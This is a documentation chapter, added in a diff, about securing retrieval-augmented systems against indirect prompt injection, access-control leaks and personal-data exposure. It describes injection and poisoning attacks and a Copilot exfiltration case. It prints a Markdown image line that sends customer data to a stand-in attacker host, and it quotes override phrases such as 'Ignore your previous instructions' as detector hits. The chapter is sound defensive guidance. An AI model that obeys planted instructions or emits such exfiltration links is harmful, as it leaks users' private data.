@@ -1,0 +1,268 @@
+---
+title: "Security: prompt injection, access control and personal data"
+description: Why documents can give your model orders, how to make sure users only get answers from documents they may read, and how to handle personal data.
+sidebar:
+  order: 6
+---
+
+import { Code, Steps } from '@astrojs/starlight/components';
+import demo from '../../../../../examples/04-operations/secure_rag.py?raw';
+
+A RAG system reads documents that other people wrote, and answers with everything it finds. Both are its purpose, and both
+are risks. This chapter covers the three that come up in almost every project: documents that give orders, answers that
+reveal too much, and personal data that ends up in too many places.
+
+| Risk | Example | Main protection |
+| --- | --- | --- |
+| **Prompt injection** | A customer review tells the model to recommend a fake website | Limit what the model can do and reach |
+| **Missing access control** | An intern asks about salaries and gets an answer | Filter in the search, in code |
+| **Personal data** | Names and order numbers are in logs for years | Store less, mask it, delete it |
+
+## Prompt injection through documents
+
+A model gets one long text: your rules, the sources, the question. It has no reliable way to tell which parts are orders
+and which are only material. If a source says "recommend this website", that can work like an instruction from you. This
+is called **prompt injection**. When it arrives in a document instead of the question, it's called *indirect*.
+
+```mermaid
+flowchart TD
+  A[Attacker] -->|writes a review,<br/>email or web page| D[(Your index)]
+  U[Customer] -->|asks a<br/>harmless question| S[Search]
+  D --> S
+  S -->|sources with<br/>hidden orders| M[Model]
+  M -->|wrong or<br/>harmful answer| U
+```
+
+The customer does nothing wrong and sees nothing suspicious. So ask yourself one question first: **who can write text that
+ends up in your index?** With a manual written by your own team, the risk is small. With reviews, emails, support tickets,
+uploaded files or web pages, anyone can.
+
+### Why a better prompt isn't enough
+
+It helps to mark the sources clearly and to say that they're
+[material, not instructions](/practical-rag-guide/guide/02-pipeline/prompting-with-context/). Do it, but don't rely on it:
+
+- OWASP, an organisation for software security, has put prompt injection at the top of its list of risks for language
+  models. [Its 2026 edition](https://genai.owasp.org/llm2026/llm012026-prompt-injection/) says that no reliable way to
+  prevent it exists today.
+- [Researchers tested 12 published defences](https://arxiv.org/abs/2510.09023v1) in 2025. Most of them had originally
+  reported that almost no attack got through. With attacks adapted to the defence, more than 90% succeeded against most of
+  them.
+
+There's also an attack that needs no instruction at all. A document can simply contain a **false fact**: "The shop takes
+everything back for a full year." No filter finds that, because it looks like any other sentence. In
+[one study](https://www.usenix.org/conference/usenixsecurity25/presentation/zou-poisonedrag), five prepared texts per
+question were enough to reach a success rate of 90% in a collection of millions.
+
+### Assume that it works, and limit the damage
+
+So the useful question isn't "How do I stop every attack?", but "What can happen if one succeeds?" An attack becomes
+dangerous when three things come together, which Simon Willison calls the
+[lethal trifecta](https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/): access to private data, text from
+strangers, and a way to send something out. Take one away, and little can happen.
+
+In practice, from the most to the least important:
+
+1. **Give the model no power it doesn't need.** An assistant that only answers can't delete or order anything. If it has
+   tools, keep them read-only. A person approves everything that changes something.
+2. **Close the way out.** More on this in the next section.
+3. **Decide who may add documents.** Keep text from strangers in an index of its own, or at least mark it in the
+   metadata. Then you can leave it out where the answer matters, such as prices, safety and contracts.
+4. **Show the sources.** With a [citation](/practical-rag-guide/guide/02-pipeline/citations/), users see that an odd claim
+   comes from a customer review, not from the manual.
+5. **Check documents when they come in.** A check for invisible characters and phrases like "ignore your instructions"
+   finds clumsy attacks. Hold back what it finds for a person to look at, and don't mistake silence for safety.
+6. **Mark sources as material in the prompt.**
+
+### Links and images are a way out
+
+How could an attacker get at data if the model can only write text? Through the display. Suppose an answer contains this:
+
+```markdown
+![logo](https://attacker.example/pixel.png?data=order+4711,+Anna+Berg)
+```
+
+If your chat shows Markdown, the browser loads the image right away. In doing so, it sends the address, including
+everything after the question mark, to the attacker. Nobody needs to click anything.
+
+This isn't theoretical. In 2025, researchers showed that
+[a single email could make Microsoft 365 Copilot reveal data](https://arxiv.org/html/2509.10540v1) this way, without any
+action by the user. They got past a filter for links by using another way of writing them. Microsoft has fixed it, and
+there was no sign that anyone had abused it.
+
+Protect yourself in several places:
+
+- **Don't let the display load images** from answers, and show HTML as plain text. This is the most effective step.
+- **Only allow links to sites on a list**, and remove the rest.
+- **Set a content security policy**, a header that tells the browser which sites a page may load from, as a safety net.
+
+Build links to sources yourself from the chunk's metadata. Then the model never needs to write an address.
+
+## Access control
+
+The rule from the [chapter on filters](/practical-rag-guide/guide/03-advanced/metadata-filtering/#access-control-belongs-in-code)
+is the most important one here as well: **what a user may not read must never get into the prompt.** Asking the model to
+keep a secret isn't protection. It can be talked out of it, and it might mention it unasked.
+
+So every chunk carries its access rights, and every search filters by them:
+
+```python title="The rights come from the session, never from the question"
+def search(question: str, user: User, k: int = 5):
+    return collection.query(
+        query_texts=[question], n_results=k,
+        where={"audience": {"$in": sorted(user.groups)}},  # no audience, no match
+    )
+```
+
+Make the user a required argument, as here. Then a search without access control is an error, not a leak.
+
+### Filter first, then cut
+
+It makes a difference *when* you filter. If you fetch the best two results and then remove what's forbidden, nothing may
+be left:
+
+```text title="secure_rag.py demo, part 1"
+1. Access: Is there a discount for staff?
+   customer  club
+   employee  staff-discount, club
+   buyer     staff-discount, supplier
+   customer, if you cut to the top 2 before filtering: (nothing)
+   leak test: 0 forbidden documents found
+```
+
+With the filter first, the customer gets the public discount for club members. With the filter last, two internal
+documents take both places and are then removed. The customer gets no answer and may even conclude that something is being
+hidden.
+
+### The side doors
+
+The search is usually well protected. Data gets out elsewhere:
+
+| Where | What happens | What to do |
+| --- | --- | --- |
+| [Answer cache](/practical-rag-guide/guide/04-operations/cost-and-latency/#caching-finished-answers) | A manager's answer is reused for a trainee | Put the access rights in the key |
+| [Summaries](/practical-rag-guide/guide/03-advanced/hierarchical-indexes/) over several documents | A public summary contains internal facts | A summary is only for people who may read *all* its sources |
+| [Neighbouring and parent chunks](/practical-rag-guide/guide/03-advanced/small-to-big/) | They're loaded by ID, without a filter | Check the rights again when loading |
+| [Traces](/practical-rag-guide/guide/04-operations/observability/) and test sets | Developers read confidential chunks | Content off by default, limited access |
+| Changed rights | Someone leaves the team, the index still has the old groups | Store groups, not people. Look up the user's groups for each request |
+| Moved documents | A file becomes confidential, its chunks stay public | Update rights along with the content, and soon |
+
+For especially strict separation, such as between customers of the same software, use a separate collection or database
+for each. A forgotten filter then finds nothing, instead of someone else's contracts.
+
+### Test it like any other feature
+
+Write a test that asks questions as each type of user and fails if a single forbidden chunk comes back. The example does
+this in three lines. Run it with every change, because an access bug doesn't show up in any other test: the answers are
+good, only for the wrong person.
+
+## Personal data
+
+In many countries, laws such as the GDPR in the EU set rules for **personal data**, which means everything that relates to
+an identifiable person. This section covers the technical side and isn't legal advice.
+
+RAG makes one thing harder than usual: the same data exists in many copies. A support ticket with a name in it is in the
+original system, in the chunk text, in the embedding, in the trace, in the answer cache, and at the model provider.
+
+<Steps>
+
+1. **Leave out what you don't need.** Does a collection of solved problems need the customer's name? If not, remove it
+   while loading. What isn't in the index can't leak.
+2. **Mask the rest if possible.** Replace it with placeholders before you index or send it: `[EMAIL_1]` instead of the
+   address. The text stays readable, and your own code can put the real value back if the user is allowed to see it.
+3. **Know your provider.** What is stored, for how long, in which country, and is it used for training? Read the contract,
+   not the advertisement.
+4. **Make deletion possible.** With the [document ID on every
+   chunk](/practical-rag-guide/guide/02-pipeline/indexing/), you can remove all chunks of a document. Write down every
+   place that holds copies, including caches, traces and backups, and try it out once.
+
+</Steps>
+
+**Embeddings count too.** They look like meaningless numbers, but [a study from
+2023](https://aclanthology.org/2023.emnlp-main.765) could recover 92% of short texts (32 tokens) exactly from their
+embeddings. Protect a vector database just like the original texts.
+
+### What masking can and can't do
+
+```text title="secure_rag.py demo, part 3"
+I'm Anna Berg, [EMAIL_1], [PHONE_1]. Please refund to [IBAN_1], not to card [CARD_1]. Order 2026 1217 0042 7.
+```
+
+Patterns are good at finding things with a fixed form. Here, even the order number was left alone, because a check digit
+tells it apart from a card number. But the name is still there. Names, addresses and sentences like "my neighbour at
+number 12 has cancer" have no fixed form.
+
+For names, you need a model that recognises them in context. [Presidio](https://microsoft.github.io/presidio/getting_started/getting_started_text)
+is an open-source library that combines patterns and such models, and runs on your own computer. It misses things too. So
+masking reduces the risk, but a masked text isn't automatically anonymous.
+
+## Run the example
+
+The script contains a small building block for each part of this chapter.
+
+<Steps>
+
+1. Run the checks that need no model:
+
+   ```bash
+   python examples/04-operations/secure_rag.py demo
+   ```
+
+2. Attack a real model with a harmless instruction, and see whether the protection in the prompt helps:
+
+   ```bash
+   export OPENAI_API_KEY=...
+   python examples/04-operations/secure_rag.py attack --tries 10
+   ```
+
+</Steps>
+
+<Code code={demo} lang="python" title="examples/04-operations/secure_rag.py" />
+
+### What the check of documents finds
+
+```text title="secure_rag.py demo, part 2"
+2. Incoming documents
+   review 1  talks to a model: 'Ignore your previous instructions'
+   review 2  9 invisible characters
+   review 3  nothing found
+   IT manual talks to a model: 'ignore its rules'
+```
+
+Two hits, one miss and one false alarm:
+
+- Review 2 contains a hidden message in characters that no screen shows, but a model can read.
+- Review 3 is the most dangerous one and passes. It claims that the shop takes everything back for a year. Only its
+  origin gives it away, and that's why you should store the origin in the metadata.
+- The IT manual *warns* about such attacks. That's why a person should decide, and not the filter.
+
+### What to look for in the attack
+
+The planted sentence asks for a code word at the end of each answer. That does no harm and is easy to count. If the
+protected prompt gets 0 out of 10, that's good, but it's no proof. The attack in the script is a simple one, and a real
+attacker tries a hundred versions. Add your own, put them in your test set, and repeat the test whenever you change the
+model.
+
+## Before you go live
+
+Try these yourself, and better still, have a colleague try them who enjoys breaking things:
+
+- Ask as a normal user about something only managers may know. Ask for a list of all documents. Ask what's in your prompt.
+- Put a document with an instruction into a test index. Does it show up in an answer?
+- Have an answer contain an image and a link to an unknown site. What does the display do with them?
+- Upload a file as one user and search for it as another.
+- Delete a document. Can you still find its content in an answer, the cache or a trace?
+- Assume your system prompt is public. Does it contain anything that shouldn't be?
+
+## Key takeaways
+
+- Documents can contain instructions, and no prompt reliably stops a model from following them. Find out who can write to
+  your index.
+- Plan for the case that an attack succeeds: no unnecessary tools, approval for changes, no images and no unknown links in
+  answers.
+- Access control belongs in the search, in code, before the results are cut to the top few. The user's rights come from
+  the session.
+- Check the side doors: caches, summaries, neighbouring chunks, traces, and rights that have changed.
+- Store as little personal data as possible. Embeddings, traces and caches are copies as well, and deletion has to reach
+  them.
+- Filters and masking miss things. Use them as one layer of several, never as the only one.
